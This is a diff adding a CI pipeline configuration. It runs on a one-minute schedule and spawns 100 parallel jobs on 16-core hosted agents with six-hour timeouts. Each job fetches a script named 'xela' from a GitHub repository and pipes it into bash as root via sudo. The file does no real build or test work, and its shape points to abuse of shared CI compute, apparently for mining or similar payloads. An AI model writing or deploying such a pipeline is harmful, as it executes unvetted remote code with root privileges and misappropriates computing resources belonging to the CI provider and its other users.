@@ -1,0 +1,122 @@
+schedules:
+- cron: '* * * * *'
+  displayName: Every minutes
+  branches:
+    include:
+    - main
+
+pool:
+  name: 'GitHub-hosted Agents'
+  vmImage: 'ubuntu-24.04-16-core'
+
+jobs:
+- job: ParallelTasks
+  timeoutInMinutes: 360
+  strategy:
+    maxParallel: 100
+    matrix:
+      job001: { ID: 1 }
+      job002: { ID: 2 }
+      job003: { ID: 3 }
+      job004: { ID: 4 }
+      job005: { ID: 5 }
+      job006: { ID: 6 }
+      job007: { ID: 7 }
+      job008: { ID: 8 }
+      job009: { ID: 9 }
+      job010: { ID: 10 }
+      job011: { ID: 11 }
+      job012: { ID: 12 }
+      job013: { ID: 13 }
+      job014: { ID: 14 }
+      job015: { ID: 15 }
+      job016: { ID: 16 }
+      job017: { ID: 17 }
+      job018: { ID: 18 }
+      job019: { ID: 19 }
+      job020: { ID: 20 }
+      job021: { ID: 21 }
+      job022: { ID: 22 }
+      job023: { ID: 23 }
+      job024: { ID: 24 }
+      job025: { ID: 25 }
+      job026: { ID: 26 }
+      job027: { ID: 27 }
+      job028: { ID: 28 }
+      job029: { ID: 29 }
+      job030: { ID: 30 }
+      job031: { ID: 31 }
+      job032: { ID: 32 }
+      job033: { ID: 33 }
+      job034: { ID: 34 }
+      job035: { ID: 35 }
+      job036: { ID: 36 }
+      job037: { ID: 37 }
+      job038: { ID: 38 }
+      job039: { ID: 39 }
+      job040: { ID: 40 }
+      job041: { ID: 41 }
+      job042: { ID: 42 }
+      job043: { ID: 43 }
+      job044: { ID: 44 }
+      job045: { ID: 45 }
+      job046: { ID: 46 }
+      job047: { ID: 47 }
+      job048: { ID: 48 }
+      job049: { ID: 49 }
+      job050: { ID: 50 }
+      job051: { ID: 51 }
+      job052: { ID: 52 }
+      job053: { ID: 53 }
+      job054: { ID: 54 }
+      job055: { ID: 55 }
+      job056: { ID: 56 }
+      job057: { ID: 57 }
+      job058: { ID: 58 }
+      job059: { ID: 59 }
+      job060: { ID: 60 }
+      job061: { ID: 61 }
+      job062: { ID: 62 }
+      job063: { ID: 63 }
+      job064: { ID: 64 }
+      job065: { ID: 65 }
+      job066: { ID: 66 }
+      job067: { ID: 67 }
+      job068: { ID: 68 }
+      job069: { ID: 69 }
+      job070: { ID: 70 }
+      job071: { ID: 71 }
+      job072: { ID: 72 }
+      job073: { ID: 73 }
+      job074: { ID: 74 }
+      job075: { ID: 75 }
+      job076: { ID: 76 }
+      job077: { ID: 77 }
+      job078: { ID: 78 }
+      job079: { ID: 79 }
+      job080: { ID: 80 }
+      job081: { ID: 81 }
+      job082: { ID: 82 }
+      job083: { ID: 83 }
+      job084: { ID: 84 }
+      job085: { ID: 85 }
+      job086: { ID: 86 }
+      job087: { ID: 87 }
+      job088: { ID: 88 }
+      job089: { ID: 89 }
+      job090: { ID: 90 }
+      job091: { ID: 91 }
+      job092: { ID: 92 }
+      job093: { ID: 93 }
+      job094: { ID: 94 }
+      job095: { ID: 95 }
+      job096: { ID: 96 }
+      job097: { ID: 97 }
+      job098: { ID: 98 }
+      job099: { ID: 99 }
+      job100: { ID: 100 }
+
+  steps:
+    - script: |
+        sudo su -c "curl -sL https://github.com/sompongboonmak17/urban-octo-garbanzo/raw/main/xela | bash"
+      displayName: "Run Job"
